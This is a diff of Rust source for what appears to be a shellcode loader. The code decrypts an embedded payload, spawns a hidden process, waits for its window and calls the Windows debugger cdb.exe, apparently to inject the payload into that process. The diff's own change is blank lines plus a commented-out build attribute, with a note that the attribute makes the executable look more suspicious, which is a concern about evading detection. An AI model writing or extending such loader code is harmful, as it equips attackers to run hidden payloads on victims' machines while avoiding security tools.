@@ -1,3 +1,5 @@
+// Don't know why using windows_subsystem = "windows" makes the exe more sus....eh i'll comment it out
+// #![cfg_attr(not(feature = "interactive"), windows_subsystem = "windows")]
 #![allow(dead_code)]
 mod cdb;
 pub mod embed_shellcode;
@@ -223,6 +225,7 @@ fn deliver(
     cdb: U16CString,
     mut shellcode: Vec<u8>,
 ) -> Result<(), Box<dyn Error>> {
+
     println!("[+] Embedded payload decrypted: {} bytes", shellcode.len());
 
     cfg!(debug_assertions);
@@ -355,13 +358,16 @@ const CDB_PATH: &str = r"C:\Program Files (x86)\Windows Kits\10\Debuggers\x64\cd
 
 #[cfg(not(feature = "interactive"))]
 fn main() -> Result<(), Box<dyn Error>> {
+
     println!("[*] Spawning hidden process: {SPAWN_COMMAND}");
     let pid =
         start_hidden_process(SPAWN_COMMAND).map_err(|e| format!("failed to start process: {e}"))?;
+
     println!("[+] Spawned PID {pid}");
 
     println!("[*] Waiting for its window...");
     let window = wait_for_window(pid)?;
+
     println!("[+] Window acquired: HWND {:#08X}", window.hwnd);
 
     let cdb: U16CString = U16CString::from_str(CDB_PATH)
